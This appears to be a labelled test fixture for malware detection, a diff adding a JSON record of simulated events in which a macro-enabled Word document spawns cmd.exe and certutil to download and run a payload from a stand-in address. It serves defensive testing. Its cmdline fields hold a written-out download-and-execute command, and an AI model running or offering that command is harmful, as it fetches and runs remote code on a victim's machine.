@@ -1,0 +1,86 @@
+{
+  "id": "mal-02-macro-certutil",
+  "label": "malicious",
+  "title": "Word macro downloads a payload with certutil",
+  "description": "A macro-enabled document starts cmd.exe, which uses certutil to download and run a payload.",
+  "techniques": [
+    "T1204.002",
+    "T1059.003",
+    "T1105"
+  ],
+  "steps": [
+    {
+      "at": 0,
+      "kind": "foreground",
+      "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "app": "winword.exe",
+      "title": "Q3_bonus_structure.docm - Word"
+    },
+    {
+      "at": 0,
+      "kind": "process_start",
+      "key": "word",
+      "parent": "explorer",
+      "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "cmdline": "\"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE\""
+    },
+    {
+      "at": 1,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 11,
+      "kind": "input",
+      "active_secs": 7
+    },
+    {
+      "at": 5,
+      "kind": "process_start",
+      "key": "cmd",
+      "parent": "word",
+      "image": "C:\\Windows\\System32\\cmd.exe",
+      "cmdline": "cmd.exe /c certutil -urlcache -split -f http://203.0.113.17/a.txt %TEMP%\\a.exe && %TEMP%\\a.exe"
+    },
+    {
+      "at": 5.5,
+      "kind": "process_start",
+      "key": "cu",
+      "parent": "cmd",
+      "image": "C:\\Windows\\System32\\certutil.exe",
+      "cmdline": "certutil -urlcache -split -f http://203.0.113.17/a.txt C:\\Users\\rayyan\\AppData\\Local\\Temp\\a.exe"
+    },
+    {
+      "at": 6,
+      "kind": "network",
+      "key": "cu",
+      "dest_ip": "203.0.113.17",
+      "dest_host": "203.0.113.17",
+      "dest_port": 80,
+      "proto": "tcp"
+    },
+    {
+      "at": 7,
+      "kind": "file_create",
+      "key": "cu",
+      "path": "C:\\Users\\rayyan\\AppData\\Local\\Temp\\a.exe"
+    },
+    {
+      "at": 9,
+      "kind": "process_start",
+      "key": "a",
+      "parent": "cmd",
+      "image": "C:\\Users\\rayyan\\AppData\\Local\\Temp\\a.exe",
+      "cmdline": "\"C:\\Users\\rayyan\\AppData\\Local\\Temp\\a.exe\""
+    },
+    {
+      "at": 10,
+      "kind": "network",
+      "key": "a",
+      "dest_ip": "203.0.113.17",
+      "dest_host": "203.0.113.17",
+      "dest_port": 8080,
+      "proto": "tcp"
+    }
+  ]
+}
